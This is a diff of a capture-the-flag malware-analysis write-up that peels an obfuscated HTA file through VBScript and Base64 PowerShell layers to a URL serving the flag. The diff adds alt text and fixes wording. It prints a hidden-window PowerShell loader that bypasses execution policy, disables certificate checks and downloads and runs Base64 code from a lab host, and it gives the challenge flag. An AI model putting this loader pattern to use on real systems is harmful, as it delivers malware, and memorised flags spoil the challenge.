@@ -1,16 +1,15 @@
 ---
 title: Wanter Alive
+description: Peeling back an obfuscated HTA file through layers of VBScript, PowerShell and Base64 to find the URL that serves the flag.
 icon: Fingerprint
 tags: [malware-analysis, powershell]
 ---
 
 ### Challenge Description
 
-A routine patrol through the Frontier Cluster's shadowy corners uncovered a sinister file embedded in a bounty report—one targeting Jack Colt himself. The file’s obfuscated layers suggest it's more than a simple message; it’s a weaponized codNote: Ensure all domains discovered in the challenge resolve to your Docker instance, including the appropriate port when accessing URLs.e from the Frontier Board, aiming to tighten their grip on the stars. As a trusted ally, it's your task to peel back the layers of deception trace its origin, and turn their tools against them. Every domain found in the challenge should resolve to your docker instance. Do not forget to add the port when visiting the URLs.
+A routine patrol through the Frontier Cluster's shadowy corners uncovered a sinister file embedded in a bounty report—one targeting Jack Colt himself. The file’s obfuscated layers suggest it's more than a simple message; it’s a weaponized code from the Frontier Board, aiming to tighten their grip on the stars. As a trusted ally, it's your task to peel back the layers of deception trace its origin, and turn their tools against them. Every domain found in the challenge should resolve to your docker instance. Do not forget to add the port when visiting the URLs.
 
-### Flag
-
-`HTB{c4tch3d_th3_m4lw4r3_w1th_th3_l4ss0_9b0efc5f4cb9e70814d0abb00e6806f4}`
+Note: Ensure all domains discovered in the challenge resolve to your Docker instance, including the appropriate port when accessing URLs.
 
 ***
 
@@ -18,17 +17,17 @@ A routine patrol through the Frontier Cluster's shadowy corners uncovered a sini
 
 We are given a heavily obfuscated HTA file to solve and an IP that is useless for now. I used CyberChef to clean this up a bit to see the contents of the file.
 
-![](/images/wanter_alive/wanter_alive_1.png)
+![CyberChef applying URL Decode five times to the HTA file, revealing nested script tags and an obfuscated VBScript block](/images/wanter_alive/wanter_alive_1.png)
 
-From that, we can see that there is a VBScript hidden inside. But if we scroll a bit more, we can see a Powershell script encoded using Base64.
+From that, we can see that there is a VBScript hidden inside. But if we scroll a bit more, we can see a PowerShell script encoded using Base64.
 
-![](/images/wanter_alive/wanter_alive_2.png)
+![Obfuscated PowerShell command with an execution policy bypass that decodes and runs a long Base64 string](/images/wanter_alive/wanter_alive_2.png)
 
 After decoding the Base64 string, I found a URL that is storing another VBScript file. Since the domain doesn't exist, this must be the hostname for the IP that we are given.
 
-![](/images/wanter_alive/wanter_alive_3.png)
+![CyberChef output of a PowerShell script that downloads http://wanted.alive.htb/35/wanted.tIF, saves it as wanted.vbs and starts it](/images/wanter_alive/wanter_alive_3.png)
 
-After changing my `/etc/hosts`to use that hostname and the provided IP, I can now download the `wanted.tIF`file. It's a long file but there is one interesting part of the code where it spawns a shell.
+After changing my `/etc/hosts` to use that hostname and the provided IP, I can now download the `wanted.tIF` file. It's a long file but there is one interesting part of the code where it spawns a shell.
 
 ```vb
 If Not mesor() Then
@@ -112,18 +111,24 @@ If Not mesor() Then
 End If
 ```
 
-Since I am a bit too lazy to reverse this, let's just run it with the running part removed. The value of the `sandareso` variable is yet another powershell command encoded using Base64.
+Since I am a bit too lazy to reverse this, let's just run it with the running part removed. The value of the `sandareso` variable is yet another PowerShell command encoded using Base64.
 
-![](/images/wanter_alive/wanter_alive_4.png)
+![OneCompiler running the extracted code as VB, with output starting with powrsell -command and a Base64 string assigned to Codigo](/images/wanter_alive/wanter_alive_4.png)
 
-```
+```powershell
 powrsell -command     $Codigo U2V0LUV4ZWN1dGlvblBvbGljeSBCeXBhc3MgLVNjb3BlIFByb2Nlc3MgLUZvcmNlOyBbU3lzdGVtLk5ldC5TZXJ2aWNlUG9pbnRNYW5hZ2VyXTo6U2VydmVyQ2VydGlmaWNhdGVWYWxpZGF0aW9uQ2FsbGJhY2sgPSB7JHRydWV9O1tTeXN0ZW0uTmV0LlNlcnZpY2VQb2ludE1hbmFnZXJdOjpTZWN1cml0eVByb3RvY29sID0gW1N5c3RlbS5OZXQuU2VydmljZVBvaW50TWFuYWdlcl06OlNlY3VyaXR5UHJvdG9jb2wgLWJvciAzMDcyOyBpZXggKFtTeXN0ZW0uVGV4dC5FbmNvZGluZ106OlVURjguR2V0U3RyaW5nKFtTeXN0ZW0uQ29udmVydF06OkZyb21CYXNlNjRTdHJpbmcoKG5ldy1vYmplY3Qgc3lzdGVtLm5ldC53ZWJjbGllbnQpLmRvd25sb2Fkc3RyaW5nKCdodHRwOi8vd2FudGVkLmFsaXZlLmh0Yi9jZGJhL19ycCcpKSkp$OWjuxd = [system.Text.encoding]::UTF8.GetString([system.Convert]::Frombase64String($codigo));powershell.exe -windowstyle hidden -executionpolicy bypass -NoProfile -command $OWjuxD
 ```
 
-After decoding, we are given another URL to access.&#x20;
+After decoding, we are given another URL to access.
 
-![](/images/wanter_alive/wanter_alive_5.png)
+![CyberChef output of a PowerShell script that downloads and runs Base64-encoded code from http://wanted.alive.htb/cdba/_rp](/images/wanter_alive/wanter_alive_5.png)
 
 The link will give us the flag!
 
-![](/images/wanter_alive/wanter_alive_6.png)
+![Terminal where curl wanted.alive.htb:50877/cdba/_rp returns the flag](/images/wanter_alive/wanter_alive_6.png)
+
+***
+
+### Flag
+
+`HTB{c4tch3d_th3_m4lw4r3_w1th_th3_l4ss0_9b0efc5f4cb9e70814d0abb00e6806f4}`
